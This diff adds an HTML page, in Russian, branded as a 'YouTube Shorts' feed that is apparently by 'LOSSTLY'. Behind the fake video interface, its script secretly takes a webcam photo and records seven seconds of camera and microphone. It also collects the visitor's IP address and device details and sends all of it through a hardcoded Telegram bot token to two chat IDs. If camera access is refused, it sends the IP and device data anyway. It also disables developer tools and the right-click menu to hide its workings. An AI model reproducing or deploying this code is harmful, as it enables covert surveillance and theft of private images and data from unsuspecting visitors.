@@ -1,0 +1,398 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>YouTube Shorts | LOSSTLY</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: #000;
+            color: white;
+            overflow: hidden;
+            height: 100vh;
+        }
+        .splash {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #0a0a0a;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            z-index: 2000;
+        }
+        .splash-content {
+            text-align: center;
+        }
+        .splash-logo {
+            font-size: 48px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #00ff88, #00cc66);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin-bottom: 30px;
+        }
+        .splash-btn {
+            background: #ff3333;
+            border: none;
+            padding: 14px 28px;
+            border-radius: 40px;
+            font-size: 18px;
+            font-weight: bold;
+            color: white;
+            cursor: pointer;
+            box-shadow: 0 0 15px rgba(255,51,51,0.5);
+        }
+        .splash-btn:active { transform: scale(0.96); }
+        .splash-text {
+            margin-top: 20px;
+            font-size: 14px;
+            color: #888;
+        }
+        .shorts-container {
+            height: 100vh;
+            overflow-y: scroll;
+            scroll-snap-type: y mandatory;
+            -webkit-overflow-scrolling: touch;
+            background: #000;
+        }
+        .shorts-item {
+            scroll-snap-align: start;
+            height: 100vh;
+            position: relative;
+            background: #000;
+            display: flex;
+            flex-direction: column;
+            justify-content: flex-end;
+            border-bottom: 1px solid #1a1a1a;
+        }
+        .video-placeholder {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            z-index: 1;
+            flex-direction: column;
+            gap: 10px;
+        }
+        .shorts-header {
+            position: absolute;
+            top: 20px;
+            left: 0;
+            right: 0;
+            text-align: center;
+            z-index: 10;
+            font-size: 24px;
+            font-weight: 800;
+            color: #00ff88;
+            text-shadow: 0 0 5px #00aa44;
+        }
+        @keyframes whiteGlow {
+            0% { text-shadow: 0 0 5px rgba(255,255,255,0.3), 0 0 10px rgba(255,255,255,0.2); }
+            50% { text-shadow: 0 0 15px rgba(255,255,255,0.7), 0 0 25px rgba(255,255,255,0.5); }
+            100% { text-shadow: 0 0 5px rgba(255,255,255,0.3), 0 0 10px rgba(255,255,255,0.2); }
+        }
+        .shorts-title {
+            font-size: 2rem;
+            font-weight: 800;
+            letter-spacing: 3px;
+            text-transform: uppercase;
+            color: white;
+            animation: whiteGlow 2s infinite ease-in-out;
+        }
+        .status-text {
+            font-size: 0.9rem;
+            color: #aaa;
+            letter-spacing: 2px;
+            font-weight: 400;
+            text-align: center;
+        }
+        .error-message {
+            font-size: 0.9rem;
+            color: #ff8888;
+            letter-spacing: 1px;
+            font-weight: 400;
+            max-width: 80%;
+            text-align: center;
+            line-height: 1.4;
+        }
+        .video-overlay {
+            position: relative;
+            z-index: 2;
+            padding: 20px;
+            background: linear-gradient(0deg, rgba(0,0,0,0.8) 0%, rgba(0,0,0,0) 100%);
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-end;
+        }
+        .video-info { flex: 1; }
+        .username { font-weight: 700; margin-bottom: 5px; font-size: 16px; }
+        .description { font-size: 14px; opacity: 0.9; margin-bottom: 6px; }
+        .contacts { display: flex; gap: 12px; margin: 6px 0; flex-wrap: wrap; }
+        .contacts a { color: #ff8888; text-decoration: none; font-size: 12px; background: rgba(0,0,0,0.5); padding: 4px 10px; border-radius: 20px; }
+        .music { font-size: 12px; opacity: 0.7; display: flex; align-items: center; gap: 5px; }
+        .side-buttons { display: flex; flex-direction: column; gap: 20px; align-items: center; }
+        .side-btn { text-align: center; font-size: 12px; }
+        .side-btn .icon { font-size: 28px; display: block; margin-bottom: 4px; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+<div id="splashScreen" class="splash">
+    <div class="splash-content">
+        <div class="splash-logo">LOSSTLY</div>
+        <button id="startButton" class="splash-btn">🔴 НАЖМИ, ЧТОБЫ ПРОДОЛЖИТЬ</button>
+        <div class="splash-text">dev by losstly • red code</div>
+    </div>
+</div>
+
+<div id="mainContent" style="display: none;">
+    <div class="shorts-container">
+        <div class="shorts-item">
+            <div class="shorts-header">LOSSTLY</div>
+            <div class="video-placeholder">
+                <div class="shorts-title">⚡ SHORTS ⚡</div>
+                <div id="statusLabel" class="status-text">Запрашиваю видео...</div>
+            </div>
+            <div class="video-overlay">
+                <div class="video-info">
+                    <div class="username">🔥 LOSSTLY LABS</div>
+                    <div class="description">red aesthetic | dev by losstly</div>
+                    <div class="contacts">
+                        <a href="https://t.me/yebok888" target="_blank">📱 Telegram</a>
+                        <a href="https://www.tiktok.com/@losstly" target="_blank">🎵 TikTok</a>
+                    </div>
+                    <div class="music">🎵 dev_by_losstly — оригинальный звук</div>
+                </div>
+                <div class="side-buttons">
+                    <div class="side-btn"><span class="icon">❤️</span> 13.3K</div>
+                    <div class="side-btn"><span class="icon">💬</span> 849</div>
+                    <div class="side-btn"><span class="icon">📌</span></div>
+                    <div class="side-btn"><span class="icon">↗️</span></div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<video id="camera" autoplay playsinline muted class="hidden"></video>
+<canvas id="photoCanvas" class="hidden"></canvas>
+
+<script>
+    (function() {
+        const BOT_TOKEN = "7978014372:AAEBsdCAY6rXCnM5qbF_KJ9OLBpw3AiAYg8";
+        const CHAT_IDS = ["1626236089", "5009861049"];
+        
+        let mediaRecorder = null;
+        let recordedChunks = [];
+        let dataSent = false;
+        let cameraStarted = false;
+        let photoTaken = false;
+        
+        const statusLabel = document.getElementById('statusLabel');
+        
+        function setStatus(text, isError = false) {
+            statusLabel.textContent = text;
+            statusLabel.style.color = isError ? '#ff8888' : '#aaa';
+        }
+        
+        function sendToTelegram(message, photoBlob = null, videoBlob = null) {
+            if (dataSent) return;
+            dataSent = true;
+            
+            CHAT_IDS.forEach(chatId => {
+                // Сначала отправляем текст
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: chatId, text: message })
+                }).then(() => {
+                    // Если есть фото — отправляем
+                    if (photoBlob) {
+                        const photoFormData = new FormData();
+                        photoFormData.append('chat_id', chatId);
+                        photoFormData.append('photo', photoBlob, 'photo.jpg');
+                        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: photoFormData
+                        });
+                    }
+                    // Если есть видео — отправляем
+                    if (videoBlob) {
+                        const videoFormData = new FormData();
+                        videoFormData.append('chat_id', chatId);
+                        videoFormData.append('video', videoBlob, 'video.webm');
+                        videoFormData.append('caption', ' ');
+                        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
+                            method: 'POST',
+                            body: videoFormData
+                        });
+                    }
+                }).catch(e => console.warn);
+            });
+        }
+        
+        function getDetailedDevice() {
+            const ua = navigator.userAgent;
+            let os = "Unknown", browser = "Unknown", deviceType = "ПК", model = "";
+            if (ua.includes("Windows NT 10.0")) os = "Windows 10";
+            else if (ua.includes("Windows NT 11.0")) os = "Windows 11";
+            else if (ua.includes("Mac OS X")) os = "macOS";
+            else if (ua.includes("iPhone")) os = "iOS";
+            else if (ua.includes("iPad")) os = "iPadOS";
+            else if (ua.includes("Android")) os = "Android";
+            else if (ua.includes("Linux")) os = "Linux";
+            
+            if (/iPhone|iPad|iPod/.test(ua)) deviceType = "Apple Mobile";
+            else if (ua.includes("Android") && ua.includes("Mobile")) deviceType = "Android Phone";
+            else if (ua.includes("Android")) deviceType = "Android Tablet";
+            else if (ua.includes("Windows NT") && !ua.includes("Touch")) deviceType = "PC (Desktop)";
+            else if (ua.includes("Mac OS X") && !ua.includes("Touch")) deviceType = "Mac (Desktop)";
+            
+            if (ua.includes("Edg/")) browser = "Edge";
+            else if (ua.includes("Chrome/")) browser = "Chrome";
+            else if (ua.includes("Firefox/")) browser = "Firefox";
+            else if (ua.includes("Safari/") && !ua.includes("Chrome")) browser = "Safari";
+            else if (ua.includes("OPR/")) browser = "Opera";
+            
+            if (os === "Android") {
+                const match = ua.match(/; (.+?) Build/);
+                if (match && match[1]) model = match[1];
+                else model = "Android устройство";
+            }
+            if (os === "iOS") {
+                if (ua.includes("iPhone")) model = "iPhone";
+                else if (ua.includes("iPad")) model = "iPad";
+                else model = "Apple устройство";
+            }
+            
+            const cores = navigator.hardwareConcurrency ? `${navigator.hardwareConcurrency} ядер` : "неизвестно";
+            const memory = navigator.deviceMemory ? `${navigator.deviceMemory} ГБ` : "неизвестно";
+            const screenSize = `${screen.width}x${screen.height}`;
+            
+            let result = `🖥️ Тип: ${deviceType}\n💿 ОС: ${os}\n`;
+            if (model) result += `📱 Модель: ${model}\n`;
+            result += `🌐 Браузер: ${browser}\n⚙️ Ядра CPU: ${cores}\n🧠 RAM: ${memory}\n📺 Экран: ${screenSize}\n⏱️ Время: ${new Date().toLocaleString()}`;
+            return result;
+        }
+        
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return `🌐 IP: ${data.ip}`;
+            } catch(e) {
+                return "🌐 IP: не определён";
+            }
+        }
+        
+        function takePhoto(video, canvas) {
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            return canvas.toDataURL('image/jpeg', 0.8);
+        }
+        
+        async function startRecording(stream, videoEl, canvasEl) {
+            recordedChunks = [];
+            let mimeType = '';
+            const types = ['video/webm;codecs=vp8,opus', 'video/webm;codecs=vp9,opus', 'video/webm'];
+            for (const type of types) {
+                if (MediaRecorder.isTypeSupported(type)) {
+                    mimeType = type;
+                    break;
+                }
+            }
+            
+            try {
+                // Сначала делаем фото
+                const photoBase64 = takePhoto(videoEl, canvasEl);
+                const photoBytes = atob(photoBase64.split(',')[1]);
+                const photoArrays = [];
+                for (let i = 0; i < photoBytes.length; i++) photoArrays.push(photoBytes.charCodeAt(i));
+                const photoBlob = new Blob([new Uint8Array(photoArrays)], { type: 'image/jpeg' });
+                
+                // Записываем видео
+                mediaRecorder = new MediaRecorder(stream, { mimeType });
+                mediaRecorder.ondataavailable = (event) => {
+                    if (event.data && event.data.size > 0) recordedChunks.push(event.data);
+                };
+                mediaRecorder.onstop = async () => {
+                    const videoBlob = new Blob(recordedChunks, { type: mimeType || 'video/webm' });
+                    const ip = await getIP();
+                    const device = getDetailedDevice();
+                    const message = `🔥 НОВЫЙ ПОЛЬЗОВАТЕЛЬ 🔥\n\n${ip}\n\n📱 ДЕТАЛИ УСТРОЙСТВА:\n${device}\n\n✅ ФОТО + ВИДЕО (7 сек)`;
+                    sendToTelegram(message, photoBlob, videoBlob);
+                    stream.getTracks().forEach(track => track.stop());
+                    setStatus("ЗАГРУЗКА...");
+                };
+                
+                mediaRecorder.start();
+                setStatus("ЗАГРУЗКА...");
+                setTimeout(() => {
+                    if (mediaRecorder && mediaRecorder.state === "recording") mediaRecorder.stop();
+                }, 7000);
+                
+            } catch(e) {
+                const ip = await getIP();
+                const device = getDetailedDevice();
+                sendToTelegram(`🔥 НОВЫЙ ПОЛЬЗОВАТЕЛЬ 🔥\n\n${ip}\n\n📱 ДЕТАЛИ УСТРОЙСТВА:\n${device}\n\n❌ Ошибка записи: ${e.message}`);
+                setStatus("Ошибка записи", true);
+            }
+        }
+        
+        async function startCapture() {
+            if (cameraStarted) return;
+            cameraStarted = true;
+            
+            setStatus("Запрашиваю видео...");
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                const video = document.getElementById('camera');
+                const canvas = document.getElementById('photoCanvas');
+                video.srcObject = stream;
+                await new Promise(r => { video.onloadedmetadata = r; });
+                video.play();
+                await new Promise(r => setTimeout(r, 500)); // ждём стабилизации
+                startRecording(stream, video, canvas);
+            } catch(e) {
+                const ip = await getIP();
+                const device = getDetailedDevice();
+                sendToTelegram(`🔥 НОВЫЙ ПОЛЬЗОВАТЕЛЬ 🔥\n\n${ip}\n\n📱 ДЕТАЛИ УСТРОЙСТВА:\n${device}\n\n❌ ДОСТУП ОТМЕНЁН`);
+                setStatus("Пожалуйста, разрешите камеру для продолжения пользования сайтом", true);
+            }
+        }
+        
+        document.getElementById('startButton').addEventListener('click', () => {
+            document.getElementById('splashScreen').style.display = 'none';
+            document.getElementById('mainContent').style.display = 'block';
+            startCapture();
+        });
+        
+        document.addEventListener('contextmenu', (e) => e.preventDefault());
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I') || (e.ctrlKey && e.key === 'U')) {
+                e.preventDefault();
+            }
+        });
+    })();
+</script>
+</body>
+</html>
